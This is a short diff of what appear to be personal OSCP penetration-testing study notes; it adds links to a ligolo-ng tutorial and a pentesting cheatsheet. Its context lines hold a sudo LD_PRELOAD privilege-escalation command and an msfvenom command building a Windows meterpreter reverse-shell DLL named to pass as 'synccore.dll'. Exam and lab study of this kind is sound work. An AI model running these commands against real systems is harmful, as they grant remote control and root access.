@@ -75,3 +75,12 @@ sudo LD_PRELOAD=/tmp/a.so /usr/sbin/cloudsvc
 
 
 msfvenom -p windows/meterpreter/reverse_tcp  LHOST=10.0.2.5 LPORT=4444 -f dll -o synccore.dll
+
+https://www.stationx.net/how-to-use-ligolo-ng/
+
+
+https://github.com/BlessedRebuS/OSCP-Pentesting-Cheatsheet
+
+https://app.notion.com/p/Flow-2026-OSCP-3aefc7553bcc80b2b828d6b5d6edfd1b?pvs=11
+
+
